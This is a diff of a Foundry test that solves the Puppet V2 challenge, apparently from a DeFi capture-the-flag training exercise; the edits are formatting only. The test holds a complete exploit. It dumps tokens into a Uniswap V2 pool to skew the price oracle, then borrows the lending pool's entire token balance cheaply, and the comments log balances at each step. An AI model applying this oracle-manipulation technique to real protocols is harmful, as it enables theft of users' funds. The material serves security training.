@@ -99,19 +99,21 @@ contract PuppetV2Challenge is Test {
      */
     function test_puppetV2() public checkSolvedByPlayer {
         //approve Router first
-        token.approve(address(uniswapV2Router), PLAYER_INITIAL_TOKEN_BALANCE );
+        token.approve(address(uniswapV2Router), PLAYER_INITIAL_TOKEN_BALANCE);
         //swap all player's token to WETH to manipulate the price
         address[] memory path = new address[](2);
         path[0] = address(token);
         path[1] = address(weth);
-        uint256[] memory wethAmountOut = uniswapV2Router.swapExactTokensForTokens(PLAYER_INITIAL_TOKEN_BALANCE, 0, path, player, block.timestamp + 1 days);
+        uint256[] memory wethAmountOut = uniswapV2Router.swapExactTokensForTokens(
+            PLAYER_INITIAL_TOKEN_BALANCE, 0, path, player, block.timestamp + 1 days
+        );
         console2.log("Player WETH balance after swap:", weth.balanceOf(player));
         // weth: 9.9e18
         (uint256 wethReserve, uint256 tokenReserve,) = uniswapV2Exchange.getReserves();
         // token: 10100 e18, weth: 9.93e16
         console2.log("Uniswap weth reserve:", wethReserve);
         console2.log("Uniswap token reserve:", tokenReserve);
-        
+
         //calculate how much WETH needed to borrow all tokens in the pool
         uint256 wethRequireForBorrow = lendingPool.calculateDepositOfWETHRequired(POOL_INITIAL_TOKEN_BALANCE);
         // wethRequireForBorrow: 2.94e19
@@ -120,7 +122,7 @@ contract PuppetV2Challenge is Test {
         // need 20 more weth, have to deposite eth to weth
         weth.deposit{value: PLAYER_INITIAL_ETH_BALANCE}();
         // player weth balance: 2.99e19 > 2.94e19
-        console2.log("player weth balance:",weth.balanceOf(player));
+        console2.log("player weth balance:", weth.balanceOf(player));
 
         // prepare for borrow
         weth.approve(address(lendingPool), weth.balanceOf(player));
@@ -128,13 +130,11 @@ contract PuppetV2Challenge is Test {
         lendingPool.borrow(POOL_INITIAL_TOKEN_BALANCE);
         // 1e24
         console2.log("play token balance after borrow:", token.balanceOf(player));
-        
+
         // transfer all tokens to recovery address
         token.transfer(recovery, token.balanceOf(player));
-        
-        
     }
-    
+
     /**
      * CHECKS SUCCESS CONDITIONS - DO NOT TOUCH
      */
